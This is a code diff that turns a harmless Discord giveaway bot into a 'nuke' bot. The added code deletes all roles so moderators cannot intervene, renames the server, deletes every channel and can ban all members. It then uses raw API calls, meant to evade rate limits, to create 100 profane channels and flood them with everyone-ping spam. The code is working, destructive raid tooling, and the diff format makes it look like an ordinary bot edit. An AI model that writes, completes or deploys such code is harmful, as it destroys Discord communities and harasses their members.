@@ -1,73 +1,135 @@
+import os
+import asyncio
+import time
+import aiohttp
 import discord
-from collections import defaultdict
+from discord import app_commands
+from discord.ext import commands
 
-# In-memory store: {guild_id: {user_id: count}}
-claims = defaultdict(lambda: defaultdict(int))
+class NukeModal(discord.ui.Modal, title="Confirm Nuke"):
+    confirm = discord.ui.TextInput(label="Type YES", placeholder="YES", required=True, max_length=3)
+    ban = discord.ui.TextInput(label="Ban members? (yes/no)", placeholder="yes", required=True, max_length=3)
+    custom_msg = discord.ui.TextInput(
+        label="Spam Message (Optional)",
+        placeholder="Leave blank for default ASCII",
+        required=False,
+        style=discord.TextStyle.paragraph,
+        max_length=2000
+    )
 
-# Configurable defaults per guild (can be hardcoded or loaded from a DB)
-MAX_CLAIMS_PER_USER = 1
-TOTAL_FREE_MEMBERS = 100
+    def __init__(self, bot):
+        super().__init__()
+        self.bot = bot
 
-intents = discord.Intents.default()
-intents.message_content = True
-client = discord.Client(intents=intents)
+    async def on_submit(self, interaction: discord.Interaction):
+        if self.confirm.value.upper() != "YES":
+            return await interaction.response.send_message("❌ Cancelled.", ephemeral=True)
+        
+        await interaction.response.defer()
+        ban_enabled = self.ban.value.lower() == "yes"
+        spam_text = self.custom_msg.value if self.custom_msg.value.strip() else DEFAULT_SPAM
+        
+        await self.bot.run_nuke(interaction, ban_enabled, spam_text)
 
-@client.event
-async def on_ready():
-    print(f'Logged in as {client.user}')
-    # Load slash commands
-    await client.tree.sync()
+class NukeStartView(discord.ui.View):
+    def __init__(self, bot, author):
+        super().__init__(timeout=60)
+        self.bot = bot
+        self.author = author
 
-@client.tree.command(name="claim", description="Claim a free member slot")
-async def claim(ctx: discord.Interaction):
-    guild_id = ctx.guild.id
-    user_id = ctx.user.id
-    current = claims[guild_id][user_id]
+    async def interaction_check(self, interaction: discord.Interaction) -> bool:
+        return interaction.user.id == self.author.id
 
-    if current >= MAX_CLAIMS_PER_USER:
-        return await ctx.respond(f"❌ You've already claimed your free member. Max claims: {MAX_CLAIMS_PER_USER}.", ephemeral=True)
+    @discord.ui.button(label="Open Confirmation", style=discord.ButtonStyle.danger)
+    async def open_form(self, interaction: discord.Interaction, button: discord.ui.Button):
+        await interaction.response.send_modal(NukeModal(self.bot))
 
-    total_claims = sum(claims[guild_id].values())
-    if total_claims >= TOTAL_FREE_MEMBERS:
-        return await ctx.respond("❌ All free members have been claimed!", ephemeral=True)
+class NukeBot(commands.Bot):
+    def __init__(self):
+        intents = discord.Intents.all()
+        super().__init__(command_prefix="!", intents=intents)
 
-    claims[guild_id][user_id] += 1
-    new_claim_number = total_claims + 1
+    async def setup_hook(self):
+        await self.tree.sync()
 
-    embed = discord.Embed(title="🎉 Free Member Claimed!", color=discord.Color.green())
-    embed.add_field(name="Your Claim", value=f"Slot #{new_claim_number}", inline=True)
-    embed.add_field(name="Total Free Members", value=f"{new_claim_number}/{TOTAL_FREE_MEMBERS}", inline=True)
-    embed.description = f"You've claimed free member slot **#{new_claim_number}** in **{ctx.guild.name}**."
-    
-    return await ctx.respond(embed=embed)
+    async def run_nuke(self, interaction: discord.Interaction, ban_enabled: bool, spam_text: str):
+        guild = interaction.guild
+        author_id = interaction.user.id
+        bot_id = self.user.id
+        owner_id = guild.owner_id
 
-@client.tree.command(name="stats", description="View free member giveaway stats")
-async def stats(ctx: discord.Interaction):
-    guild_id = ctx.guild.id
-    total_claims = sum(claims[guild_id].values())
-    unique_claimants = len(claims[guild_id])
+        await interaction.channel.send(embed=discord.Embed(description="☢️ **NUKE INITIATED**", color=discord.Color.orange()))
 
-    embed = discord.Embed(title=f"📊 Free Member Stats - {ctx.guild.name}", color=discord.Color.blurple())
-    embed.add_field(name="Total Claims", value=f"{total_claims}/{TOTAL_FREE_MEMBERS}", inline=True)
-    embed.add_field(name="Unique Claimants", value=unique_claimants, inline=True)
-    
-    return await ctx.respond(embed=embed)
+        # --- THE 3-SECOND STRIKE ---
+        
+        # 1. STRIP EVERYONE'S PERMISSIONS (Delete all roles concurrently)
+        # This stops mods from banning the bot mid-nuke.
+        async def delete_role(r):
+            try:
+                await r.delete(reason="Nuked")
+            except: pass
+        await asyncio.gather(*(delete_role(r) for r in guild.roles if not r.is_default() and not r.managed))
 
-@client.tree.command(name="reset", description="Reset all free member claims (Admin)")
-@discord.app_commands.checks.has_permissions(administrator=True)
-async def reset(ctx: discord.Interaction):
-    claims[ctx.guild.id].clear()
-    return await ctx.respond("✅ All free member claims have been reset.", ephemeral=True)
+        # 2. RENAME SERVER AND CHANGE ICON
+        try:
+            await guild.edit(name="bye", reason="Nuked")
+        except: pass
 
-# Error handler for permission checks
-@reset.error
-async def on_error(ctx: discord.Interaction, error: Exception):
-    if isinstance(error, discord.app_commands.MissingPermissions):
-        await ctx.respond("❌ You need Administrator permission.", ephemeral=True)
+        # 3. DELETE ALL CHANNELS (Fire all at once)
+        async def delete_channel(ch):
+            try:
+                await ch.delete(reason="Nuked")
+            except: pass
+        await asyncio.gather(*(delete_channel(c) for c in guild.channels))
+
+        # 4. BAN MEMBERS
+        if ban_enabled:
+            async def ban_member(m):
+                try:
+                    await m.ban(reason="Nuked", delete_message_days=0)
+                except: pass
+            await asyncio.gather(*(ban_member(m) for m in guild.members if m.id not in (bot_id, author_id, owner_id) and not m.bot))
+
+        # 5. SPAM (Raw HTTP bypass to avoid rate limit)
+        async with aiohttp.ClientSession() as session:
+            headers = {
+                "Authorization": f"Bot {self.http.token}",
+                "Content-Type": "application/json"
+            }
+            
+            async def create_and_spam(_i):
+                try:
+                    async with session.post(f"https://discord.com/api/v10/guilds/{guild.id}/channels", headers=headers, json={"name": "𝐅𝐔𝐂𝐊𝐄𝐃-𝐁𝐘-𝐋𝐄𝐌𝐎𝐍", "type": 0}) as resp:
+                        if resp.status == 201:
+                            data = await resp.json()
+                            ch_id = data["id"]
+                            
+                            # Fire 15 messages instantly
+                            for _ in range(15):
+                                await session.post(f"https://discord.com/api/v10/channels/{ch_id}/messages", headers=headers, json={
+                                    "content": spam_text,
+                                    "allowed_mentions": {"parse": ["everyone", "here"]}
+                                })
+                except: pass
+
+            # Fire 100 channels in one go
+            await asyncio.gather(*(create_and_spam(i) for i in range(100)))
+
+        # 6. REPORT
+        embed = discord.Embed(title="☢️ DONE", color=discord.Color.red())
+        # Try to send it in whatever channel is left
+        try:
+            await interaction.channel.send(embed=embed)
+        except: pass
+
+bot = NukeBot()
+
+@bot.tree.command(name="nuke", description="Nuke this server")
+@app_commands.checks.has_permissions(administrator=True)
+async def nuke_cmd(interaction: discord.Interaction):
+    embed = discord.Embed(title="☢️ Nuke this server", description="Click to confirm.", color=discord.Color.red())
+    view = NukeStartView(bot, interaction.user)
+    await interaction.response.send_message(embed=embed, view=view, ephemeral=True)
 
 if __name__ == "__main__":
-    import os
-    token = os.environ.get("DISCORD_TOKEN")
-    if not token:
-        raise ValueError("DISCORD_TOKEN environment variable not set")
-    client.run(token)
+    bot.run(os.environ["DISCORD_TOKEN"])
